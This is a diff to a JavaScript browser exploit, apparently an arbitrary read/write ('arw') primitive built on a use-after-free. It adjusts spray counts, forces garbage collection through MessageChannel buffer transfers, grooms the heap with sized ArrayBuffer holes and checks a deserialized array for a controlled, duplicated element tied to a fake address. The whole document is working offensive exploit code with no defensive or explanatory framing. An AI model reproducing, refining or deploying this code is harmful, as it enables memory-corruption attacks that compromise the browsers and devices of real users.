@@ -442,7 +442,7 @@ var arw = {
     var RW_BUF_SZ = 0x100;
     var CELL_SZ = 0x30;
     var IDENT_OFF = 0x20;
-    var CARRIER_SLOTS = 250000;
+    var CARRIER_SLOTS = 400000;
 
     var _ehRaw = new ArrayBuffer(8);
     var _ehU32 = new Uint32Array(_ehRaw);
@@ -546,36 +546,46 @@ var arw = {
         carrier[0] = fakeHost; carrier[1] = targetHolder;
         carrier[2] = fakeHost; carrier[3] = targetHolder;
 
-        // Phase C: FREE carrier — make it eligible for GC
-        carrier = null;
-
-        // Phase D: after delay, GC runs, then groom + deserialize
+        // Phase C: 100ms delay (matches core.js COMPOSE_DELAY_MS) to let
+        // carrier settle on heap, then FREE + gc + groom + deserialize all
+        // synchronously (matches beginComposition → runGroomAndLoad flow)
         setTimeout(function() {
           try {
-            // Critical barrier: force layout/GC activity
-            if (barrierDiv) {
-              barrierDiv.textContent = 'SSV-' + attemptNum;
-              void barrierDiv.offsetWidth;
-            }
-            try { void new Blob(['barrier'], { type: 'text/plain' }); } catch(e) {}
+            // FREE carrier — same as core.js beginComposition lines 1437-1448
+            carrier = null;
+            try { if (typeof gc === 'function') gc(); } catch(e2) {}
+            try { if (typeof window.gc === 'function') window.gc(); } catch(e2) {}
 
-            // Grooming
-            var keepAlive = new Array(20);
+            // Allocation pressure to trigger GC on freed carrier
+            var gcCh = new MessageChannel();
+            gcCh.port2.close();
+            var gcPressure1 = new ArrayBuffer(0x100000);
+            gcCh.port1.postMessage(0, [gcPressure1]);
+            gcPressure1 = null;
+            var gcPressure2 = new ArrayBuffer(0x100000);
+            gcCh.port1.postMessage(0, [gcPressure2]);
+            gcPressure2 = null;
+            gcCh = null;
+
+            // Grooming (immediately after carrier free, like core.js)
+            var keepAlive = new Array(60);
             var ki = 0;
             var ch = new MessageChannel();
             ch.port2.close();
 
-            for (i = 0; i < 4; i++) keepAlive[ki++] = new ArrayBuffer(0x4000);
+            // Drain: fill free lists (core.js mem4: 8 × 0x4000)
+            for (i = 0; i < 24; i++) keepAlive[ki++] = new ArrayBuffer(0x8000);
 
-            var slab = new ArrayBuffer(0x10000);
+            // Slab: large alloc then free (core.js default: 0x400000)
+            var slab = new ArrayBuffer(0x100000);
             ch.port1.postMessage(0, [slab]);
             slab = null;
 
             var bH1 = new ArrayBuffer(sw.bfly);
             var bH2 = new ArrayBuffer(sw.bfly);
-            var sep = new ArrayBuffer(0x4000);
+            var sep = new ArrayBuffer(0x8000);
             var earlyH = new ArrayBuffer(sw.early);
-            var guard = new ArrayBuffer(0x18000);
+            var guard = new ArrayBuffer(0x40000);
             var pred = new ArrayBuffer(sw.pred);
             var finalH = new ArrayBuffer(sw.final);
 
@@ -588,6 +598,15 @@ var arw = {
             keepAlive[ki++] = guard;
             keepAlive[ki++] = pred;
 
+            // Critical barrier (core.js defaultCriticalBarrier lines 1358-1371)
+            if (barrierDiv) {
+              barrierDiv.textContent = 'SSV-' + attemptNum + '-' + _hexN(fakeAddr);
+              void barrierDiv.offsetWidth;
+            }
+            try { void new Blob([_hexN(fakeAddr)], { type: 'text/plain' }); } catch(e3) {}
+            try { sessionStorage.setItem('ssv_barrier_' + attemptNum, _hexN(fakeAddr)); } catch(e3) {}
+
+            // Free holes (creates gaps for deserialization butterfly)
             ch.port1.postMessage(0, [bH1, bH2, earlyH, finalH]);
 
             // Deserialize
@@ -600,9 +619,11 @@ var arw = {
 
             var arrLen = result.length;
             if (result[1] === result[2]) {
+              var ctrl = result[0xffff];
+              var hasGC = typeof gc === 'function' || typeof window.gc === 'function';
               result = null;
               history.replaceState(null, '');
-              resolve({ ok: false, reason: 'dup=true len=' + arrLen });
+              resolve({ ok: false, reason: 'dup=true len=' + arrLen + ' ctrl=' + ctrl + ' gc=' + hasGC + ' fake=' + _hexN(fakeAddr & 0xffffffff) });
               return;
             }
 
